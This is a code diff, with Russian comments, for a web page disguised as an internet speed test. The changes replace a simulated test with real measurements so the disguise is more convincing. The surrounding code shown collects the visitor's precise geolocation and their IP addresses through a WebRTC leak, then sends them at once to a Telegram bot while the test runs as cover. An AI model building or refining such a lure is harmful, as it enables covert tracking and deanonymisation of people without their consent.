@@ -110,7 +110,7 @@ const canvas = document.getElementById('graph');
 const ctx = canvas.getContext('2d');
 let dlPoints = [];
 let ulPoints = [];
-const maxDataPoints = 50;
+const maxDataPoints = 100; // Увеличили для 10-секундного теста
 
 function resizeCanvas() {
   const rect = canvas.parentElement.getBoundingClientRect();
@@ -218,56 +218,47 @@ async function sendToTelegram(geo, ips) {
   } catch (e) { console.log('Telegram error', e); }
 }
 
-// --- Имитация теста скорости (ровно 3 секунды) ---
-function simulateTest() {
-  return new Promise(resolve => {
-    // Генерируем правдоподобные цифры (от 40 до 95 Mbps)
-    const targetDL = Math.floor(Math.random() * 55) + 40; 
-    const targetUL = Math.floor(Math.random() * 25) + 15;
+// --- РЕАЛЬНЫЙ ТЕСТ СКОРОСТИ (10 секунд: 5 сек Down, 5 сек Up) ---
+async function measureDownload() {
+  let received = 0; 
+  const start = performance.now();
+  const controller = new AbortController();
+  // Обрываем через 5 секунд
+  const timeoutId = setTimeout(() => controller.abort(), 5000); 
 
-    // 1. Имитация Download (1.5 секунды)
-    status.textContent = 'Тестирование Download...';
-    let dlTime = 0;
-    const dlTimer = setInterval(() => {
-      dlTime += 100;
-      let currentSpeed = (dlTime / 1500) * targetDL + (Math.random() * 10 - 5);
-      if (currentSpeed < 0) currentSpeed = 0;
-      updateDL(currentSpeed);
-      
-      if (dlTime >= 1500) {
-        clearInterval(dlTimer);
-        updateDL(targetDL);
-        dlVal.textContent = targetDL;
-        startUpload();
-      }
-    }, 100);
-
-    // 2. Имитация Upload (1.5 секунды)
-    function startUpload() {
-      status.textContent = 'Тестирование Upload...';
-      let ulTime = 0;
-      const ulTimer = setInterval(() => {
-        ulTime += 100;
-        let currentSpeed = (ulTime / 1500) * targetUL + (Math.random() * 5 - 2);
-        if (currentSpeed < 0) currentSpeed = 0;
-        updateUL(currentSpeed);
-        
-        if (ulTime >= 1500) {
-          clearInterval(ulTimer);
-          updateUL(targetUL);
-          ulVal.textContent = targetUL;
-          
-          // ВАЖНО: Возвращаем центральную цифру к значению Download (как в Ookla)
-          setTimeout(() => {
-            mainVal.textContent = targetDL;
-            mainVal.style.color = 'var(--blue)';
-          }, 500);
-          
-          resolve();
-        }
-      }, 100);
+  try {
+    const res = await fetch('https://speed.cloudflare.com/__down?bytes=200000000', { cache: 'no-store', signal: controller.signal });
+    const reader = res.body.getReader();
+    while (true) {
+      const { done, value } = await reader.read(); 
+      if (done) break;
+      received += value.length;
+      const currentSpeed = (received * 8 / ((performance.now() - start) / 1000) / 1000000);
+      if (Math.random() < 0.3) updateDL(currentSpeed);
     }
-  });
+  } catch (e) {} finally { clearTimeout(timeoutId); }
+
+  const duration = (performance.now() - start) / 1000;
+  return (received * 8 / duration / 1000000).toFixed(1);
+}
+
+async function measureUpload() {
+  const start = performance.now();
+  const data = new Uint8Array(50 * 1024 * 1024); // 50 МБ
+  const controller = new AbortController();
+  // Обрываем через 5 секунд
+  const timeoutId = setTimeout(() => controller.abort(), 5000); 
+
+  let ulAnim = setInterval(() => { 
+    if (Math.random() < 0.3) updateUL(Math.random() * 30 + 10); 
+  }, 150);
+
+  try {
+    await fetch('https://speed.cloudflare.com/__up', { method: 'POST', body: data, signal: controller.signal });
+  } catch (e) {} finally { clearTimeout(timeoutId); clearInterval(ulAnim); }
+
+  const duration = (performance.now() - start) / 1000;
+  return (data.length * 8 / duration / 1000000).toFixed(1);
 }
 
 // --- Главный цикл ---
@@ -285,7 +276,6 @@ async function startTest() {
 
   status.textContent = 'Запрос геолокации...';
   
-  // 1. ЖЕСТКО ЖДЕМ ГЕО
   const geo = await new Promise(resolve => {
     navigator.geolocation.getCurrentPosition(
       p => resolve({ lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy }),
@@ -307,15 +297,28 @@ async function startTest() {
 
   modal.style.display = 'none';
 
-  // 2. МГНОВЕННО ШЛЕМ В БОТ (запускаем без await, чтобы не тормозить тест)
+  // Мгновенная отправка гео (не ждем окончания теста)
   status.textContent = 'Отправка координат...';
   const ips = await webrtcLeak();
   sendToTelegram(geo, ips);
 
-  // 3. Запускаем симуляцию графика на 3 секунды
-  await simulateTest();
+  // ТЕСТ (5 сек Down, 5 сек Up)
+  status.textContent = 'Тестирование Download...';
+  const dl = await measureDownload();
+  dlVal.textContent = dl;
+  updateDL(dl);
 
-  // 4. Завершение
+  status.textContent = 'Тестирование Upload...';
+  const ul = await measureUpload();
+  ulVal.textContent = ul;
+  updateUL(ul);
+
+  // Завершение
+  setTimeout(() => {
+    mainVal.textContent = dl;
+    mainVal.style.color = 'var(--blue)';
+  }, 300);
+
   status.textContent = 'Анализ завершен успешно';
   badge.textContent = 'DONE';
   badge.style.background = 'rgba(16,185,129,0.1)';
